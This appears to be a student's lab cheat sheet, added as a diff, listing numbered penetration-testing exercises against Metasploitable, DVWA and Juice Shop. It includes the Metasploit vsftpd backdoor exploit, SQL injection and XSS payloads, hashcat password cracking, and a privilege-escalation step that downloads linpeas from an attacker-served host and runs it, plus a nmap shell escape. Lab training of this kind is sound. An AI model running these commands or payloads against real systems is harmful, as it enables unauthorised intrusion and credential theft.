@@ -1,0 +1,72 @@
+exp-1
+nmap -sS metaip
+namp -sn metaip
+amass enum -passive -d ajiet.edu.in
+
+exp-2
+sudo apt install nikto -y
+nikto -h metaip -o output.txt
+
+exp-3
+msfconsole
+search vsftpd
+use exploit/unix/ftp/vsftpd_234_backdoor
+set RHOSTS metaip
+run
+whoami
+ls
+
+exp-4
+sudo apt install docker.io -y
+sudo systemctl enable docker
+sudo systemctl start docker
+sudo docker pull vulnerables/web-dvwa
+sudo docker run -d --name dvwa -p 8080:80 vulnerables/web-dvwa
+login admin/password-reset database-securitylevellow-sqlinjection 1,1' or '1'='1
+
+exp-5
+sudo apt install -y docker.io
+sudo systemctl enable docker
+sudo systemctl start docker
+sudo docker pull bkimminich/juice-shop
+sudo docker run -d --name juice-shop -p 3000:3000 bkimminich/juice-shop
+http://localhost:3000
+burpsuite-proxy-interceptor on-browser-juiceshoplogin ' OR 1=1-- 
+searchbar juiceshop <iframe src = "javascript:alert('XSS')">,<script>alert('XSS')</script>
+
+exp-6
+sudo apt install hashid -y
+sudo apt install hashcat -y
+sudo apt install wordlists,sudo apt install --reinstall wordlists
+ls /usr/share/wordlists/ (rockyou.txt.gz)
+sudo gunzip /usr/share/wordlists/rockyou.txt.gz
+nano hash.txt
+hashid -m hash.txt
+hashcat -m 0 -a 0 hash.txt /usr/share/wordlists/rockyou.txt
+hashcat -m 0 --show hash.txt
+
+exp-8
+msfconsole
+wget http://github.com/carlospolop/PEASS-ng/releases/latest/download/linpeas.sh
+python3 -m http.server 8000
+2nd
+wget http://10.0.2.3(meta ip):8000/linpeas.sh
+chmod +x linpeas.sh
+./linpeas.sh
+nmap --interactive
+!sh
+whoami
+
+exp-9
+sudo apt install -y docker.io
+sudo systemctl enable docker
+sudo systemctl start docker
+sudo docker pull bkimminich/juice-shop
+sudo docker run -d --name juice-shop -p 3000:3000 bkimminich/juice-shop
+http://localhost:3000
+sudo apt install zaproxy -y
+zaproxy
+automated scan-url juiceshop-attack(spider attack)
+login juiceshop ' or 1=1-- ,searchbar <script>alert('XSS')</script>
+ZAP Alerts panel → read all vulnerabilities → note severity + CVE numbers
+
